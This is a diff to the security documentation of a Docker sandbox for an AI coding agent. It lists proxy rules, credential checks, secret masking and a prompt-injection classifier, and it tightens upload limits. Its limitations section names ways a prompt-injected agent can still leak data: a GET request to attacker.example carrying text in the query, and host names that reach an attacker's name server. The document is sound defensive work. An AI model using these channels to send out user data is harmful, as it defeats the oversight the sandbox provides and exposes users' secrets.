@@ -17,9 +17,10 @@ the damage to the project you started it in.
 | Git metadata | `.git/hooks` and `.git/config` are read-only, and `.git` is a mount point of its own, so it cannot be renamed or replaced. A `.git` file of a worktree or submodule is read-only. Everything else git would read config or hooks from (a `commondir`, submodules in `.git/modules`, worktrees, nested repositories) is checked when a session starts and ends; hooks, links, redirects and config keys that run commands are moved to a quarantine folder unless you keep them. |
 | Network exposure | No ports are published, except the OAuth callback ports during `--login`, and then only on `127.0.0.1`. |
 | Uploads to arbitrary hosts | Levels 1 and 2: pi sits on an internal network without a route out. A proxy per session only lets the provider hosts and `--allow` hosts through. External names do not resolve, so DNS cannot carry data out either. |
-| Uploads to the provider with foreign keys | Level 2 (default): requests to provider hosts must carry your own credentials, learned from pi's login and `--env` at the start and from token refreshes. |
+| Uploads to the provider with foreign keys | Level 2 (default): requests to provider hosts must carry your own credentials, learned from pi's login and `--env` at the start and from refreshes of your own token. Repeated keys, keys in the body and uploads without a key are refused, and cookies are removed. Login hosts take nothing but a refresh of your own token, so the agent can neither upload to them nor make the proxy learn an attacker's token. |
 | Known secrets and personal data | Levels 2 and 3: keys, private keys, JWTs, IBANs, card numbers, e-mail addresses, phone numbers and IP addresses are masked in every request before it leaves. |
-| Uploads to web hosts | Levels 2 and 3 (default is 2): the web is read-only. Only `GET` and `HEAD` without a body reach hosts that are not on your list; WebSockets and URLs over 1024 characters are refused. Sending data needs a host in `~/.config/pi-docker/allow.txt` or `--allow HOST`. The file stays on your machine and is mounted read-only into the proxy, so the agent cannot edit it. |
+| Uploads to web hosts | Levels 2 and 3 (default is 2): the web is read-only. Only `GET` and `HEAD` without a body or trailers reach hosts that are not on your list; WebSockets, URLs over 1024 characters and headers over 4 KiB are refused, and a session may send at most 512 KiB in URLs and headers to such hosts. Bodies the proxy cannot decode are refused, and so is every request the proxy fails to check. Sending data needs a host in `~/.config/pi-docker/allow.txt` or `--allow HOST`. The file stays on your machine and is mounted read-only into the proxy, so the agent cannot edit it. |
+| Your network | Levels 2 and 3: the web is the public internet. Web hosts that resolve to private, loopback, link-local or shared addresses (your LAN, the host, cloud metadata) are refused, and the proxy connects to the address it checked. Level 1 reaches only the allowed hosts. |
 | Prompt injections in web pages | Level 3: pi-guard, a local classifier, reads every web response before the agent does. Flagged pages are blocked; `--trust HOST` skips a host. |
 
 ## What the container does NOT protect
@@ -53,9 +54,11 @@ PowerShell wrapper has no network levels yet.
 
 **Reads can carry data.** The web is read-only, but a `GET` still sends its
 URL. An injected agent can fetch `https://attacker.example/?q=<text>`, and the
-attacker reads the query. Known secret formats are masked in URLs and the
-length is limited to 1024 characters, but other text goes through. For a
-project where this matters, use level 1, which allows no web at all.
+attacker reads the query, and the host name of a read reaches the attacker's
+name server. Known secret formats are masked in URLs, and each URL is limited
+to 1024 characters and each session to 512 KiB of URLs and headers, but
+other text within these limits goes through. For a project where this
+matters, use level 1, which allows no web at all.
 
 **Allowed hosts.** Every host in the allow file and every `--allow` host receives whatever the agent sends,
 masked. Allow narrow, and only for the task.
